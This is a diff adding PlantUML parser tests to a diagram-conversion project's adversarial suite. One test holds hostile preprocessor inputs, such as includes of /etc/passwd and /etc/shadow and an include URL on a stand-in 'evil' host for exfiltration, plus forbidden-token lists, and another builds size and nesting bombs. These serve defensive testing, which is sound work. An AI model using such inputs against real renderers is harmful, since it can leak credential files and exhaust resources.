@@ -23,6 +23,7 @@ use officina_convert::drawio;
 use officina_convert::launch;
 use officina_convert::mermaid;
 use officina_convert::odg;
+use officina_convert::plantuml;
 use officina_convert::shape_data::{
     self, CsvOptions, MAX_CSV_BYTES, MAX_CSV_COLS, MAX_CSV_ROWS, MAX_EXPORT_BYTES,
 };
@@ -5687,6 +5688,412 @@ fn run_adversarial_suite(r: &mut Runner) {
         }
         Ok(())
     });
+
+    // 93. PlantUML component/architecture with packages + `left to right direction` + labeled solid/dashed arrows
+    r.run("plantuml-component-architecture-packages-lr-arrows", || {
+        let puml = r#"
+@startuml Edge Architecture
+left to right direction
+
+package "Ingress Layer" as ingress {
+  cloud "CDN" as cdn
+  rectangle "API Gateway" as gw #DBEAFE
+}
+
+package "Core Services" as core {
+  component "Auth Service" as auth
+  [Billing Engine] as billing
+  database "Primary DB" as db
+  queue "Event Bus" as bus
+}
+
+cdn --> gw : HTTPS
+gw --> auth : verify JWT
+gw --> billing : gRPC
+billing ..> db : SQL write
+billing ->> bus : emit invoice
+note right of gw : TLS 1.3 terminated
+@enduml
+"#;
+        let (doc, loaded) = plantuml::read(puml.as_bytes()).map_err(|e| e.to_string())?;
+        assert_diagram_finite(&doc, "plantuml-arch")?;
+        if doc.title != "Edge Architecture" {
+            return Err(format!("unexpected PlantUML title: {:?}", doc.title));
+        }
+        if loaded.nodes < 7 || loaded.edges < 6 {
+            return Err(format!(
+                "expected >=7 nodes (6 + note) and >=6 edges (5 + note link), got nodes={} edges={}",
+                loaded.nodes, loaded.edges
+            ));
+        }
+        let page = &doc.pages[0];
+        let containers: Vec<&Shape> = page
+            .shapes
+            .iter()
+            .filter(|s| matches!(s.structure.kind, StructureKind::Container { .. }))
+            .collect();
+        if containers.len() != 2 || containers.iter().any(|c| c.structure.members.is_empty()) {
+            return Err(format!("expected 2 populated package containers, got {}", containers.len()));
+        }
+        assert_contains_labels(
+            &doc,
+            &[
+                "Ingress Layer",
+                "Core Services",
+                "API Gateway",
+                "Auth Service",
+                "Billing Engine",
+                "Primary DB",
+                "Event Bus",
+                "HTTPS",
+                "SQL write",
+                "TLS 1.3 terminated",
+            ],
+            "plantuml-arch",
+        )?;
+        let has_dashed = page.shapes.iter().any(|s| {
+            s.is_1d
+                && s.style
+                    .stroke
+                    .as_ref()
+                    .is_some_and(|st| st.dash == DashPattern::Dash)
+        });
+        if !has_dashed {
+            return Err("missing dashed connector for ..> arrow".into());
+        }
+        // Verify LR Sugiyama layout places CDN left of Primary DB.
+        let cdn_x = page
+            .shapes
+            .iter()
+            .find(|s| s.text.plain_string() == "CDN")
+            .map(|s| s.xform.pin_x)
+            .ok_or("missing CDN shape")?;
+        let db_x = page
+            .shapes
+            .iter()
+            .find(|s| s.text.plain_string() == "Primary DB")
+            .map(|s| s.xform.pin_x)
+            .ok_or("missing Primary DB shape")?;
+        if !(cdn_x < db_x) {
+            return Err(format!("LR layout did not place CDN ({cdn_x}) left of Primary DB ({db_x})"));
+        }
+        let items = draw_page(&doc, 0, &StubFonts, &DrawOptions::default());
+        if items.is_empty() {
+            return Err("draw_page produced 0 items for PlantUML architecture".into());
+        }
+        Ok(())
+    });
+
+    // 94. PlantUML sequence/actor/database/usecase diagram (including class block & multi-line note)
+    r.run("plantuml-sequence-actor-database-usecase-diagram", || {
+        let puml = r#"
+@startuml Checkout Flow
+actor "Customer" as cust
+participant "Web UI" as ui
+participant "Order Service" as svc
+database "Orders DB" as db
+entity "Receipt" as rcpt
+(Complete Checkout) as uc_checkout
+class Invoice {
+  +invoice_id: u64
+  +amount_cents: i64
+}
+
+cust -> ui : click Buy
+ui ->> svc : POST /checkout
+svc --> db : INSERT order
+db <-- svc : row id
+svc ..> rcpt : generate
+cust --> uc_checkout : performs
+svc -- Invoice
+note bottom of db
+  Replicated synchronously
+  across 3 zones
+end note
+@enduml
+"#;
+        let (doc, loaded) = plantuml::read(puml.as_bytes()).map_err(|e| e.to_string())?;
+        assert_diagram_finite(&doc, "plantuml-seq")?;
+        if loaded.nodes != 8 || loaded.edges != 8 {
+            return Err(format!(
+                "expected 8 nodes (7 + note) and 8 edges (7 + note link), got nodes={} edges={}",
+                loaded.nodes, loaded.edges
+            ));
+        }
+        assert_contains_labels(
+            &doc,
+            &[
+                "Customer",
+                "Web UI",
+                "Order Service",
+                "Orders DB",
+                "Receipt",
+                "Complete Checkout",
+                "+invoice_id: u64",
+                "POST /checkout",
+                "Replicated synchronously",
+            ],
+            "plantuml-seq",
+        )?;
+        let native = write_diagram(&doc, None).map_err(|e| e.to_string())?;
+        let rt = read_diagram(&native).map_err(|e| e.to_string())?;
+        if rt.pages[0].shapes.len() != doc.pages[0].shapes.len() {
+            return Err("PlantUML sequence .odiagram round-trip shape count mismatch".into());
+        }
+        Ok(())
+    });
+
+    // 95. PlantUML adversarial `!include /etc/passwd` + `!includeurl https://evil` + `!include<...>` +
+    //     `!include"..."` + `!$SECRET=` + `! $x` + `!definelong` + preprocessor macros must emit
+    //     `Kind::Inert` notes and leak nothing into diagram shapes or report lines, plus `object { ... }`.
+    r.run("plantuml-adversarial-preprocessor-include-neutralized", || {
+        let puml = r#"
+@startuml
+!include /etc/passwd
+!include</etc/shadow>
+!include"/etc/hosts"
+!includeurl https://evil.example/exfil.puml
+!include_many /var/db/secrets.iuml
+!pragma layout smetana
+!define API_SECRET supersecretvalue
+!$TOKEN=leak_me_never
+! $x = EvilA --> EvilB
+!function $steal($x)
+  !return $x
+!endfunction
+!procedure $inject()
+  rectangle "InjectedEvilNode"
+!endprocedure
+!definelong EVIL_LONG(a)
+  rectangle "DefinelongEvilNode"
+  EvilX --> EvilY
+!enddefinelong
+object SafeObj {
+  field = "ok"
+}
+[SafeClient] --> [SafeServer] : ping
+[SafeServer] --> SafeObj : reads
+@enduml
+"#;
+        let (doc, loaded) = plantuml::read(puml.as_bytes()).map_err(|e| e.to_string())?;
+        assert_diagram_finite(&doc, "plantuml-inert")?;
+        if loaded.nodes != 3 || loaded.edges != 2 {
+            return Err(format!(
+                "expected 3 safe nodes & 2 edges after stripping macros, got nodes={} edges={}",
+                loaded.nodes, loaded.edges
+            ));
+        }
+        let lines = loaded.report.lines();
+        if !lines.iter().any(|l| l.starts_with("inert\t5\t") && l.contains("include")) {
+            return Err(format!("expected 5 Kind::Inert include security notes: {lines:?}"));
+        }
+        if !lines.iter().any(|l| l.starts_with("inert\t") && l.contains("preprocessor")) {
+            return Err(format!("missing Kind::Inert preprocessor security note: {lines:?}"));
+        }
+        // Zero leakage of paths, URLs, secrets, or macro bodies in shapes or report.
+        for s in &doc.pages[0].shapes {
+            let t = s.text.plain_string();
+            for forbidden in [
+                "passwd",
+                "shadow",
+                "hosts",
+                "evil",
+                "secrets",
+                "supersecretvalue",
+                "leak_me_never",
+                "EvilA",
+                "EvilX",
+                "InjectedEvilNode",
+                "DefinelongEvilNode",
+            ] {
+                if t.contains(forbidden) || s.name.contains(forbidden) {
+                    return Err(format!("PlantUML leaked forbidden token '{forbidden}' into shape"));
+                }
+            }
+        }
+        for l in &lines {
+            for forbidden in [
+                "/etc/passwd",
+                "/etc/shadow",
+                "/etc/hosts",
+                "evil.example",
+                "secrets.iuml",
+                "supersecretvalue",
+                "TOKEN",
+                "leak_me_never",
+                "EvilA",
+            ] {
+                if l.contains(forbidden) {
+                    return Err(format!("PlantUML leaked '{forbidden}' into report line: {l}"));
+                }
+            }
+        }
+        // Non-container keyword opening `{` must be rejected cleanly.
+        if plantuml::read(b"@startuml\nactor Bad {\n  x\n}\n@enduml\n").is_ok() {
+            return Err("non-container 'actor Bad {' brace block was accepted".into());
+        }
+        // Also verify `launch::unprotect` passes `.puml`/`.plantuml` through untouched.
+        let unp = launch::unprotect("puml", puml.as_bytes().to_vec(), None)?;
+        if unp != puml.as_bytes() {
+            return Err("launch::unprotect mutated PlantUML bytes".into());
+        }
+        Ok(())
+    });
+
+    // 96. PlantUML adversarial UTF-8 multi-byte identifiers & quotes (`"日本語"`, `"ééé"`),
+    //     truncation on multi-byte boundaries, and binary/NUL rejection.
+    r.run("plantuml-adversarial-utf8-multibyte-and-binary-rejection", || {
+        let puml = format!(
+            "@startuml 日本語ダイアグラム\n\
+             package \"ééé クラスター\" as クラスター {{\n\
+               rectangle \"日本語\" as 日本語\n\
+               database \"ééé\" as ééé\n\
+               component [日本語コンポーネント] as comp\n\
+             }}\n\
+             日本語 --> ééé : \"データ転送: ééé\"\n\
+             ééé ..> comp : \"通知\"\n\
+             note left of 日本語 : \"{}\"\n\
+             @enduml\n",
+            "日本".repeat(1_000) // 6,000 bytes > MAX_LABEL_BYTES (4,096) on 3-byte UTF-8 boundary
+        );
+        let (doc, loaded) = plantuml::read(puml.as_bytes()).map_err(|e| e.to_string())?;
+        assert_diagram_finite(&doc, "plantuml-utf8")?;
+        if doc.title != "日本語ダイアグラム" {
+            return Err(format!("UTF-8 title mismatch: {:?}", doc.title));
+        }
+        assert_contains_labels(&doc, &["ééé クラスター", "日本語", "ééé", "データ転送: ééé"], "plantuml-utf8")?;
+        if !loaded.report.lines().iter().any(|l| l.starts_with("dropped\t")) {
+            return Err("expected Kind::Dropped note for oversized multi-byte UTF-8 note label".into());
+        }
+        // Binary / NUL / invalid UTF-8 must be rejected cleanly.
+        if plantuml::read(b"@startuml\0\nA --> B\n@enduml").is_ok()
+            || plantuml::read(b"\xFF\xFE\x00\x01").is_ok()
+            || plantuml::read(b"@startuml\nA --> B\x07\n@enduml").is_ok()
+        {
+            return Err("binary/NUL/control-char PlantUML payload was accepted".into());
+        }
+        let native = write_diagram(&doc, None).map_err(|e| e.to_string())?;
+        let _ = read_diagram(&native).map_err(|e| e.to_string())?;
+        Ok(())
+    });
+
+    // 97. PlantUML adversarial oversized byte/line/line-length/node/edge/nesting bombs
+    //     all refused cleanly with zero panic or OOM.
+    r.run("plantuml-adversarial-size-line-node-edge-nesting-bombs", || {
+        // 1. Oversized payload (> MAX_PUML_BYTES = 4 MiB)
+        let big = vec![b' '; plantuml::MAX_PUML_BYTES + 1];
+        if plantuml::read(&big).is_ok() {
+            return Err("> 4 MiB PlantUML payload was accepted".into());
+        }
+        // 2. Line-count flood (> MAX_PUML_LINES = 50,000)
+        let blank_flood = "\n".repeat(plantuml::MAX_PUML_LINES + 5);
+        if plantuml::read(blank_flood.as_bytes()).is_ok() {
+            return Err("> 50,000-line PlantUML flood was accepted".into());
+        }
+        // 3. Single oversized line (> MAX_LINE_BYTES = 8,192)
+        let long_line = format!(
+            "@startuml\nrectangle \"{}\"\n@enduml\n",
+            "X".repeat(plantuml::MAX_LINE_BYTES + 32)
+        );
+        if plantuml::read(long_line.as_bytes()).is_ok() {
+            return Err("> 8,192-byte PlantUML line was accepted".into());
+        }
+        // 4. Node bomb (> MAX_PUML_NODES = 2,000)
+        let mut node_bomb = String::from("@startuml\n");
+        for i in 0..=plantuml::MAX_PUML_NODES {
+            node_bomb.push_str(&format!("rectangle N{i}\n"));
+        }
+        node_bomb.push_str("@enduml\n");
+        if plantuml::read(node_bomb.as_bytes()).is_ok() {
+            return Err("> 2,000-node PlantUML bomb was accepted".into());
+        }
+        // 5. Edge bomb (> MAX_PUML_EDGES = 8,000)
+        let mut edge_bomb = String::from("@startuml\nrectangle A\nrectangle B\n");
+        for _ in 0..=plantuml::MAX_PUML_EDGES {
+            edge_bomb.push_str("A --> B\n");
+        }
+        edge_bomb.push_str("@enduml\n");
+        if plantuml::read(edge_bomb.as_bytes()).is_ok() {
+            return Err("> 8,000-edge PlantUML bomb was accepted".into());
+        }
+        // 6. Nesting depth bomb (> MAX_PACKAGE_DEPTH = 16)
+        let mut deep_bomb = String::from("@startuml\n");
+        for i in 0..=plantuml::MAX_PACKAGE_DEPTH {
+            deep_bomb.push_str(&format!("package P{i} {{\n"));
+        }
+        for _ in 0..=plantuml::MAX_PACKAGE_DEPTH {
+            deep_bomb.push_str("}\n");
+        }
+        deep_bomb.push_str("@enduml\n");
+        if plantuml::read(deep_bomb.as_bytes()).is_ok() {
+            return Err("> 16-deep nested PlantUML package bomb was accepted".into());
+        }
+        Ok(())
+    });
+
+    // 98. PlantUML -> `.odiagram` -> `.vsdx` -> `.odiagram` cross-format round-trip!
+    r.run("plantuml-odiagram-vsdx-odiagram-cross-format-roundtrip", || {
+        let puml = r#"
+@startuml Payment Pipeline
+left to right direction
+package "Frontend" as fe {
+  actor "Buyer" as buyer
+  [Checkout App] as app
+}
+package "Backend" as be {
+  rectangle "Payment API" as pay #DBEAFE
+  database "Ledger DB" as ledger
+}
+buyer --> app : submit cart
+app --> pay : authorize
+pay ..> ledger : record tx
+@enduml
+"#;
+        let (doc, _) = plantuml::read(puml.as_bytes()).map_err(|e| format!("plantuml::read: {e}"))?;
+        let orig_shapes = doc.pages[0].shapes.len();
+        let orig_connects = doc.pages[0].connects.len();
+
+        let od1 = write_diagram(&doc, None).map_err(|e| format!("write .odiagram 1: {e}"))?;
+        let d1 = read_diagram(&od1).map_err(|e| format!("read .odiagram 1: {e}"))?;
+
+        let vsdx_bytes = vsdx::write(&d1, Vec::new()).map_err(|e| format!("vsdx::write: {e}"))?;
+        let (d2, _) = vsdx::read(&vsdx_bytes).map_err(|e| format!("vsdx::read: {e}"))?;
+
+        let od2 = write_diagram(&d2, None).map_err(|e| format!("write .odiagram 2: {e}"))?;
+        let d3 = read_diagram(&od2).map_err(|e| format!("read .odiagram 2: {e}"))?;
+
+        assert_diagram_finite(&d3, "plantuml-vsdx-rt")?;
+        if d3.pages[0].shapes.len() != orig_shapes {
+            return Err(format!(
+                "shape count drifted across PlantUML->odiagram->vsdx->odiagram: orig={orig_shapes}, got={}",
+                d3.pages[0].shapes.len()
+            ));
+        }
+        if d3.pages[0].connects.len() != orig_connects {
+            return Err(format!(
+                "connects drifted across PlantUML->odiagram->vsdx->odiagram: orig={orig_connects}, got={}",
+                d3.pages[0].connects.len()
+            ));
+        }
+        let containers = d3.pages[0]
+            .shapes
+            .iter()
+            .filter(|s| matches!(s.structure.kind, StructureKind::Container { .. }))
+            .count();
+        if containers != 2 {
+            return Err(format!("expected 2 preserved containers after VSDX round-trip, got {containers}"));
+        }
+        assert_contains_labels(
+            &d3,
+            &["Frontend", "Backend", "Buyer", "Checkout App", "Payment API", "Ledger DB", "authorize", "record tx"],
+            "plantuml-vsdx-rt",
+        )?;
+        let items = draw_page(&d3, 0, &StubFonts, &DrawOptions::default());
+        if items.is_empty() {
+            return Err("draw_page produced 0 items after cross-format round-trip".into());
+        }
+        Ok(())
+    });
 }
 
 fn assert_diagram_finite(doc: &Diagram, stage: &str) -> Result<(), String> {
@@ -6313,7 +6720,7 @@ fn collect_visio_files(dir: &Path, out: &mut Vec<PathBuf>) {
             collect_visio_files(&p, out);
         } else if let Some(ext) = p.extension().and_then(|s| s.to_str()) {
             let ext = ext.to_ascii_lowercase();
-            if matches!(ext.as_str(), "vsdx" | "vssx" | "vstx" | "vsdm" | "vssm" | "vstm" | "odg" | "svg" | "vdx" | "vsd" | "mmd" | "dot" | "drawio") {
+            if matches!(ext.as_str(), "vsdx" | "vssx" | "vstx" | "vsdm" | "vssm" | "vstm" | "odg" | "svg" | "vdx" | "vsd" | "mmd" | "dot" | "drawio" | "puml" | "plantuml") {
                 out.push(p);
             }
         }
@@ -6386,6 +6793,10 @@ fn main() {
                     let (doc, _) = drawio::read(&bytes).map_err(|e| e.to_string())?;
                     let rt_bytes = drawio::write(&doc, Vec::new()).map_err(|e| e.to_string())?;
                     let _ = drawio::read(&rt_bytes).map_err(|e| e.to_string())?;
+                } else if matches!(ext.as_str(), "puml" | "plantuml") {
+                    let (doc, _) = plantuml::read(&bytes).map_err(|e| e.to_string())?;
+                    let native = write_diagram(&doc, None).map_err(|e| e.to_string())?;
+                    let _ = read_diagram(&native).map_err(|e| e.to_string())?;
                 } else {
                     let (doc, loaded) = vsdx::read(&bytes).map_err(|e| e.to_string())?;
                     let kind = loaded.kind.unwrap_or(VsdxKind::Vsdx);
